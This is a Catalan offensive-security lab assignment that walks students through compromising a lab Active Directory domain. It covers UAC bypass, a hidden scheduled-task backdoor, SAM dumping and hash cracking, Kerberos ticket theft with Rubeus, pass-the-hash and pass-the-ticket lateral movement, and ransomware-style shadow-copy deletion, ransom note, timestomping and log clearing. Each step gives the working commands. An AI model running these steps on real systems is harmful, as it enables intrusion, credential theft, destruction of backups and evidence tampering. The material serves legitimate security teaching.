@@ -1,0 +1,206 @@
+
+Domini, Kerberos i Impacte Total
+
+
+Pràctica 4 Final: "Operation Endgame" – Domini, Kerberos i Impacte Total
+Durada estimada: 3 hores
+Objectiu: Consolidar l'accés en un equip Windows 10 client (Persistència), extreure i crackejar els seus hashes locals (Keymaker), robar tiquets Kerberos de la memòria per pivotar cap al Controlador de Domini (Island Hopping) i simular un atac de Ransomware destruint còpies de seguretat i esborrant els logs (Anti-Forense).
+
+Pròleg: La Caiguda del Castell
+L'auditoria arriba al seu clímax. Heu aconseguit comprometre l'ordinador d'un treballador corrent (Windows 10). Ara heu d'ancorar-vos al sistema perquè no us facin fora si el reinicien.
+El vostre veritable objectiu, però, és el "Cervell" de l'empresa: el Controlador de Domini d'Active Directory (Windows Server 2008). Sabeu que un administrador va iniciar sessió fa poc al Windows 10, així que la seva contrasenya xifrada (Hashes) o el seu tiquet d'accés (Kerberos) han d'estar flotant per la memòria RAM. Si aconseguiu forjar la clau i saltar al servidor principal, la xarxa serà vostra. Un cop allà, executareu l'Operació "Terra Cremada".
+
+ Nota de Preparació del Laboratori
+El Metasploitable 3 (WinServer 2008) ha d'estar promogut a Controlador de Domini (DC) d'Active Directory ( empresa[cognomAlumne].local).
+El Windows 10 MiniOS ha d'estar unit a aquest domini.
+Simulació de l'entorn: Abans de l'atac, l’alumne ha d'iniciar sessió al Windows 10 amb l'usuari Administrador del Domini, i després tancar la sessió o bloquejar-la per deixar el Tiquet Kerberos (TGT) a la memòria LSASS. Després, accediu al Win10 amb l'usuari ras.
+
+FASE 1: Fantasmes a la Màquina (Bypass UAC i Persistència)
+Teoria aplicada (Persistències i RATs)
+Aconseguiu una sessió inicial de Meterpreter al Windows 10.
+Utilitzeu un mòdul com exploit/windows/local/bypassuac_fodhelper per saltar l'UAC i obtenir privilegis de SYSTEM.
+Crearem una tasca programada oculta (una "porta del darrere") que sobrevisqui als reinicis:
+schtasks /create /sc ONSTART /tn "ServeiOcult_[PrimerCognom]" /tr "C:\Windows\System32\cmd.exe /c calc.exe" /ru SYSTEM
+Validació: Comproveu-ho amb schtasks /query | findstr [PrimerCognom] i feu captura.
+
+FASE 2: Extracció Local i Cracking (El Keymaker)
+Teoria aplicada: Extracció SAM, Força Bruta i Taules Rainbow
+Des de la vostra sessió SYSTEM, feu un bolcat del registre SAM per obtenir les contrasenyes locals del Windows 10:
+reg save hklm\sam C:\Users\Public\sam.hiv
+reg save hklm\system C:\Users\Public\system.hiv
+Baixeu-vos els fitxers al Kali Linux i extraieu els hashes NTLM amb impacket-secretsdump.
+El Cracking: Utilitzeu hashcat o john per crackejar el hash local de l'usuari del Windows 10.
+El mètode Rainbow: Agafeu un d'aquests hashes NTLM locals i poseu-lo a la web CrackStation.net. Fes una captura de pantalla demostrant com una Taula Rainbow trenca el hash en mil·lisegons.
+
+FASE 3: Robatori d'Identitat (Kerberos Triage & Dump)
+Teoria aplicada: Obtenint tiquets de Kerberos 
+Anem a pel premi gros: l'administrador del domini. Pugeu les eines Rubeus.exe i PsExec.exe a Windows 10.
+Pujada d'eines: Des de la sessió de Meterpreter al Windows 10, pugeu els binaris necessaris:
+upload /usr/share/windows-resources/binaries/psexec.exe C:\\Users\\Public\\psexec.exe
+upload /ruta/a/Rubeus.exe C:\\Users\\Public\\Rubeus.exe
+Acceptar llicència: Executeu PsExec una vegada per acceptar els termes de Microsoft (si no ho feu, la Fase 4 fallarà en silenci):
+shell -> C:\Users\Public\psexec.exe /accepteula
+Llisteu els tiquets Kerberos de la memòria:
+Rubeus.exe triage
+Busqueu el tiquet de l'Administrador on el servei sigui krbtgt (Ticket Granting Ticket) i anoteu-ne el LUID.
+Feu el volcat d'aquest tiquet en format Base64:
+Rubeus.exe dump /luid:[LUID] /service:krbtgt /nowrap
+Copieu el super-codi Base64, és la clau del domini.
+
+FASE 4: Island Hopping (Pass-The-Ticket i Pass-The-Hash cap al DC)
+Teoria aplicada: PtT i PsExec
+En aquesta fase demostrarem que podem conquerir el Controlador de Domini (WinServer 2008) de dues maneres diferents segons el material robat a la Fase 2 i 3.
+🔹 Manera A: Pass-The-Hash (El salt des de Kali)
+Aquesta tècnica s'usa quan tenim el Hash NTLM de l'administrador però no tenim connexió directa amb el domini des de Kali.
+Aneu al vostre Kali Linux i obriu una terminal nova.
+Utilitzeu el Hash NTLM robat a la Fase 2 per saltar directament al servidor mitjançant el protocol WMI (més silenciós que SMB):
+impacket-wmiexec -hashes ":[EL_TEU_HASH_NTLM]" Administrator@[IP_SERVER_2008]
+Captura OBLIGATÒRIA: Executeu hostname i whoami. Heu d'aparèixer com a Administrador dins del Server 2008.
+🔹 Manera B: Pass-The-Ticket (El salt des del Client Win10)
+Aquesta és la tècnica "nativa" de l'Active Directory. No usem hashes, sinó el tiquet Kerberos robat a la Fase 3. S'executa dins del Windows 10.
+Torneu a la shell de Windows 10.
+Injecteu el tiquet: Utilitzeu el codi Base64 robat anteriorment per "disfressar" la vostra sessió d'usuari ras com si fos l'administrador:
+Rubeus.exe ptt /ticket:[BASE64_DEL_TIQUET_COPIAT]
+El Salt amb PsExec: Un cop el tiquet està a la memòria, utilitzeu l'eina PsExec per demanar una shell al servidor. Com que teniu el tiquet, Windows no us demanarà contrasenya:
+PsExec.exe -accepteula \\[IP_SERVER_2008] cmd.exe
+Captura OBLIGATÒRIA: Dins de la nova consola, executeu ipconfig i whoami. Heu de demostrar que esteu executant comandes al servidor remot des del client Windows 10.
+ Per què fem servir les dues? 
+Pass-The-Hash: És ideal per a l'atacant que vol una consola ràpida des del seu propi ordinador (Kali).
+Pass-The-Ticket: És la tècnica més avançada i difícil de detectar, ja que a ulls del Windows Server 2008, el "salt" sembla una connexió administrativa totalment legítima que ve d'un ordinador de la pròpia empresa (Win10).
+
+FASE 5: Operació Terra Cremada (Sabotatge i Simulació de Ransomware)
+Teoria aplicada: Impacte - Esborrat de Còpies i Notes de Rescat
+Un atac de Ransomware no és només encriptar; primer s'asseguren que la víctima no es pugui recuperar.
+A la shell del Controlador de Domini (via PsExec), destruïu les Instantànies de Volum (Shadow Copies) silenciosament:
+vssadmin.exe delete shadows /all /quiet
+bcdedit /set recoveryenabled no
+Simulació de Xifratge Selectiu: Aneeu a l'escriptori de l'Administrador i creeu un fitxer amb informació confidencial. Després (si el Windows té Powershell), simuleu que el xifreu creant un fitxer ZIP protegit amb contrasenya i esborreu l'original (simulant l'algorisme de xifratge del ransomware):
+cd C:\Users\Administrator\Desktop
+echo "DADES BANCARIES I PASSWORDS IMPORTANTS" > dades_sensibles.txt
+powershell Compress-Archive -Path dades_sensibles.txt -DestinationPath dades_xifrades.zip
+del dades_sensibles.txt
+
+
+La Nota de Rescat: Deixeu el segell del vostre APT al mateix escriptori:
+echo TOTS ELS TEUS FITXERS HAN ESTAT XIFRATS. PAGA 50 BITCOINS A L'APT-[PrimerCognom] O PUBLICAREM LES DADES. > README_RESCAT_[PrimerCognom].txt
+
+FASE 6: Fantasmes en la Boira (Timestomping i Neteja de Logs)
+Teoria aplicada: Eliminació de traces i Timestomping
+Engany Forense: Falsifiqueu la data de creació de la nota de rescat mitjançant Powershell remot (perquè sembli de fa anys):
+powershell.exe -Command "$(Get-Item 'C:\Users\Administrator\Desktop\RANSOM_[PrimerCognom].txt').CreationTime = '01/01/2005 12:00:00'"
+Valideu-ho amb dir /T:C i feu captura de l'engany.
+L'esborrat final: Budeu els registres d'esdeveniments abans de desaparèixer:
+wevtutil cl system
+wevtutil cl application
+wevtutil cl security
+
+INFORME FINAL I REFLEXIÓ (Obligatòria)
+(Respon a la memòria. L'ús del color BLAU en aquestes respostes és OBLIGATORI).
+Taules Rainbow vs Entorns Moderns (CA 4.2): A la Fase 2 heu comprovat com de letals són les Taules Rainbow (ex: CrackStation). No obstant això, investiga per què aquests atacs ja gairebé no tenen èxit contra bases de dades modernes gràcies a l'ús d'una tècnica anomenada "Salting". (Per què Windows no usa Salting per defecte al protocol NTLM antic?).
+
+Kerberos vs NTLM (CA 4.3): Què és exactament el TGT (Ticket Granting Ticket) ? Per què injectar un tiquet (Pass-The-Ticket) es considera molt més indetectable per saltar a altres màquines que utilitzar un atac de Pass-The-Hash NTLM mitjançant eixes com WMIexec?
+
+El Cigne Negre Forense (Event 1102): A la Fase 6 heu usat wevtutil cl per netejar els logs (Pàg. 71). Què és l'Event 1102 i per què buidar tota la paperera alertarà directament el SOC / Blue Team? Argumenta per què un atacant silenciós preferiria utilitzar l'eina auditpol.exe esmentada al temari.
+
+BloodHound i els Atacs de Domini: Si en la Fase 1 la xarxa tingués 5.000 ordinadors, cercar usuaris a mà seria impossible. Segons el PDF (Pàg. 32-33), què és l'eina gràfica BloodHound i com ajuda els atacants a descobrir "camins d'escalada de privilegis" en un Active Directory?
+
+La Dualitat del RAT (CA 4.4): Explica la diferència tècnica i ètica entre un Remote Access Tool (Eina legítima d'administració com PsExec) i un Remote Access Trojan (Malware) si a la pràctica fan exactament el mateix: permetre el control remot.
+
+La Doble Extorsió i els Happy Blogs (Impacte): A la Fase 5 heu simulat un atac de Ransomware xifrant dades i deixant una nota. Segons la teoria de les pàgines 73 i 75 del PDF, què són els "Happy Blogs" de la Dark Web? Explica amb les teves paraules per què els grups de Ransomware actuals utilitzen el model de Doble Extorsió en comptes de conformar-se només amb el xifratge de fitxers.
+
+
+PtH vs PtT: A la Fase 4 hem vist que amb PtH entrem des de Kali i amb PtT entrem des del Win10. Si l'empresa tingués un tallafocs (Firewall) que bloquegés les connexions de xarxa des de IPs desconegudes (com la de Kali), quina de les dues tècniques seria l'única que ens permetria acabar l'atac i per què?
+
+
+
+
+⚠️ IA-PROOF CHECK (Control de Frau):
+A la captura del Rubeus dump, el Base64 és enorme, però s'ha de veure la primera línia que indica l'extracció de l'usuari i el Domain:[ElVostreDominiLocal].
+A la captura de la Fase 4 (PsExec), l'alumne ha d'executar ipconfig a més del whoami per validar que la IP on està la consola és efectivament la del Windows Server 2008 (DC) i la MAC adress no és la de Kali.
+La nota de rescat i la tasca programada han de contenir el nom i cognom de l'alumne.
+A la fase de Timestomping, s'ha d'adjuntar la captura del directori on es vegi explícitament que la data de creació és 2005.
+Totes les respostes de la Reflexió Final han d'estar redactades amb les paraules de l'alumne i pintades de color blau.
+
+Memòria i Lliurament de la Pràctica
+Per validar l'assoliment dels objectius d'aquesta pràctica, cada alumne haurà de lliurar un document (en format PDF) a mode de memòria justificativa.
+Aquest document haurà d'incloure totes les captures de pantalla rellevants (especialment aquelles marcades com a IA-Proof Check, on s'ha de veure la identitat de l'alumne o les IPs locals) i les explicacions necessàries redactades amb paraules pròpies per tal de demostrar que s'han dut a terme i entès cadascuna de les fases (des de la creació de la persistència inicial i el bolcat de la SAM, passant pel robatori de tiquets Kerberos amb Rubeus i el moviment lateral, fins a les accions de sabotatge tipus Ransomware i la neteja de traces anti-forense).
+A més, caldrà incloure l'apartat de "Reflexió Final", on totes les respostes explicatives han d'anar formatades amb el text en color blau. La memòria ha de permetre al docent fer un seguiment clar de la feina realitzada i la seva correcta avaluació.
+
+Recursos i Documentació Externa
+Per poder aprofundir en els conceptes tractats durant la pràctica i resoldre les preguntes de la reflexió final, teniu a la vostra disposició els següents recursos:
+MITRE ATT&CK Framework: Guia global sobre tàctiques i tècniques adversarials. Vegeu especialment les tàctiques de Persistence (TA0003), Lateral Movement (TA0008) i Impact (TA0040).
+GhostPack / Rubeus (GitHub): Repositori oficial i documentació de l'eina Rubeus, imprescindible per entendre la interacció amb l'API de Kerberos de Windows, extracció de TGTs i atacs Pass-The-Ticket.
+SecureAuth Impacket (GitHub): Col·lecció de classes en Python per treballar amb protocols de xarxa. Conté la documentació oficial per entendre com funcionen les eines de moviment lateral com psexec.py i wmiexec.py.
+Microsoft Learn - Event ID 1102: Documentació oficial sobre com Windows registra els esdeveniments de seguretat, útil per investigar la naturalesa de l'esdeveniment 1102 (The audit log was cleared).
+BloodHound AD (GitHub): Repositori i documentació per entendre com funciona aquesta eina d'enumeració basada en la teoria de grafs i com revela els camins d'escalada de privilegis (Attack Paths) en un Active Directory.
+CrackStation - Hashing Security: Informació detallada i tècnica sobre com funcionen les Taules Rainbow pre-calculades i per què el mètode de Salting en criptografia moderna els ha restat efectivita
+PsExec.exe (Microsoft Sysinternals): Enllaç oficial per descarregar l'eina PsExec. És una utilitat llegítima d'administració de sistemes que permet executar processos en remots, molt utilitzada en auditories de Moviment Lateral.
+Explicació Tècnica del Pass-The-Hash (MITRE ATT&CK): Documentació detallada sobre la tècnica PtH. Explica com els adversaris utilitzen el resum NTLM en lloc de la contrasenya en clar per moure's per la xarxa.
+Impacket Suite (Explicació de wmiexec): Pàgina oficial del projecte Impacket. Inclou detalls sobre com wmiexec utilitza el protocol WMI per permetre el Pass-The-Hash de manera més sigil·losa que PsExec.
+
+
+
+
+
+
+ANNEX: Guia ràpida per crear el Domini a Windows Server 2008
+Abans de començar la pràctica, el servidor ha d'actuar com a "Cervell" de la xarxa (Controlador de Domini). Per fer-ho, cal instal·lar els Serveis de Domini d'Active Directory (AD DS).
+Pas 1: Preparatius essencials
+Contrasenya forta: Windows no et deixarà crear un domini si l'usuari Administrador té una contrasenya en blanc o feble. Canvia la contrasenya local de l'Administrador a una de complexa (ex: P@ssw0rd2026!).
+IP Estàtica (Recomanat): Assegura't que el servidor té una IP fixa a la xarxa interna del VirtualBox (ex: 192.168.56.10).
+Pas 2: Executar "dcpromo" (El mag de creació)
+A Windows Server 2008 no cal navegar per menús complicats, només executar un programa:
+Prem la tecla Windows + R per obrir el quadre d'execució.
+Escriu dcpromo i prem Enter. Això obrirà l'Assistent d'Instal·lació d'Active Directory.
+Si et demana instal·lar els binaris de l'Active Directory prèviament, deixa que ho faci (triga uns segons).
+Pas 3: Configuració de l'Assistent
+Dins de la finestra del dcpromo, segueix aquests passos:
+Pàgina de benvinguda: Fes clic a Next (Següent). (Ignora els avisos de compatibilitat).
+Tria la configuració de desplegament: Selecciona "Create a new domain in a new forest" (Crear un domini nou en un bosc nou) i fes clic a Next.
+Nom del Domini FQDN: Escriu el nom del teu domini de pràctiques. Per exemple: empresa[cognom].local (o [cognom].local). Fes clic a Next.
+Nivell funcional del bosc: Selecciona Windows Server 2008 (o R2 si t'apareix) i fes clic a Next.
+Opcions addicionals del controlador: Assegura't que la casella DNS server està marcada (un domini necessita DNS per funcionar). Fes clic a Next.
+Nota: Si et surt un avís dient que no es pot crear una delegació de DNS, fes clic a "Yes / Sí" per continuar. És normal en un laboratori.
+Rutes de la base de dades (SYSVOL): Deixa les rutes per defecte (C:\Windows\NTDS, etc.) i fes clic a Next.
+Contrasenya de Restauració (DSRM): Introdueix una contrasenya segura per a mode de recuperació (pots posar la mateixa que la de l'Administrador per no oblidar-la, ex: P@ssw0rd2026!).
+Resum: Revisa-ho tot, fes clic a Next i marca la casella "Reboot on completion" (Reiniciar en finalitzar).
+El servidor instal·larà la base de dades, configurarà el DNS i es reiniciarà. Quan torni a encendre's, si et fixes en la pantalla de login, veuràs que ja no diu Administrador, sinó EMPRESA\Administrator. Ja tens el Controlador de Domini actiu!
+
+Pas 4: Unir el Windows 10 al nou Domini (Client)
+Ara cal dir-li al Windows 10 que obeeixi al nou servidor. A la màquina Windows 10:
+Configurar el DNS: Ves a la configuració de xarxa (Adaptador IPv4) del Windows 10 i posa com a Servidor DNS preferit la IP del teu Windows Server 2008. Això és vital, si no ho fas, el Win10 no trobarà el domini empresa.local.
+Unir-se al domini:
+Ves a Configuració > Sistema > Sobre (Acerca de) > Canviar el nom d'aquest equip (Avançat) o Renombrar aquest PC.
+Fes clic al botó "Canviar..." (Change...).
+A la secció "Membre de", marca Domini i escriu empresa.local.
+Et demanarà credencials. Has de posar les de l'administrador del servidor:
+Usuari: empresa\Administrator
+Contrasenya: P@ssw0rd2026!
+T'apareixerà un missatge de "Benvingut al domini empresa.local". Reinicia el Windows 10.
+Un cop reiniciat, per simular el laboratori de la pràctica, inicia sessió una vegada al Windows 10 amb l'usuari empresa\Administrator. Tanca la sessió, i després entra amb l'usuari normal del Windows 10. D'aquesta manera deixaràs el famós Tiquet Kerberos (TGT) a la memòria a punt per ser robat amb Rubeus!
+
+
+
+
+
+ El Full de Ruta de l'Alumne (Mini Guia de l'Operació)
+PREPARACIÓ (La Trampa)
+Unir al Domini: L'alumne uneix el Windows 10 al domini de l'Active Directory (Controlat pel Windows Server 2008).
+L'esquer (Bait): Inicia sessió al Windows 10 amb l'usuari Administrador del Domini i tanca la sessió. (Això deixa el Tiquet Kerberos - TGT de l'administrador flotant a la memòria RAM del Windows 10).
+El punt de partida: L'alumne inicia sessió al Windows 10 amb un usuari ras (sense privilegis). L'atac comença aquí.
+EXECUCIÓ DE L'ATAC (Fases de la Pràctica)
+PAS 1: Entrar i quedar-se (Persistència).
+L'alumne hackeja el Windows 10 des del seu Kali (aconseguint un Meterpreter). Com que és un usuari ras, fa un Bypass de l'UAC per ser SYSTEM. Un cop ho és, crea una Tasca Programada oculta perquè la seva "porta del darrere" sobrevisqui si l'usuari reinicia l'ordinador.
+PAS 2: Saqueig Local (Cracking).
+Aprofitant que ja és SYSTEM, fa un bolcat de la base de dades local (SAM) del Windows 10. S'emporta els hashes al Kali, els trenca amb Hashcat/John i comprova com de ràpid cauen usant Rainbow Tables a CrackStation.
+PAS 3: Robatori de Claus (Kerberos Dump).
+L'alumne sap que l'administrador va entrar fa poc (La Trampa). Puja l'eina Rubeus al Windows 10 i furga per la memòria RAM (LSASS) fins que troba el Tiquet Kerberos (TGT) de l'administrador, i el copia en format Base64.
+PAS 4: El Salt (Pass-The-Ticket i Moviment Lateral).
+L'alumne injecta aquest tiquet robat a la seva pròpia sessió de Windows 10. Com per art de màgia, el Windows 10 es pensa que ell és l'Administrador del Domini. Aprofita aquest poder per llançar PsExec cap al Windows Server 2008 i obtenir una shell remota al "Cervell" de l'empresa.
+PAS 5: El cop de gràcia (Ransomware).
+Ara té el control total del servidor principal. Executa les accions d'impacte: destrueix les còpies de seguretat ocultes (vssadmin delete shadows), inutilitza la recuperació del sistema (bcdedit), simula xifrar les dades sensibles i deixa una Nota de Rescat a l'escriptori del Servidor.
+PAS 6: Convertir-se en un fantasma (Anti-Forense).
+Abans de desconnectar-se, l'alumne manipula el temps temporal (Timestomping) perquè la nota de rescat sembli creada l'any 2005. Finalment, executa wevtutil per esborrar tots els registres (Logs) de Windows.
+FINAL: L'alumne marxa, deixant un servidor destruït, inrecuperable i sense cap registre que expliqui com, quan o des d'on s'ha fet l'atac. Elabora l'informe responent a les reflexions tècniques.
+
+
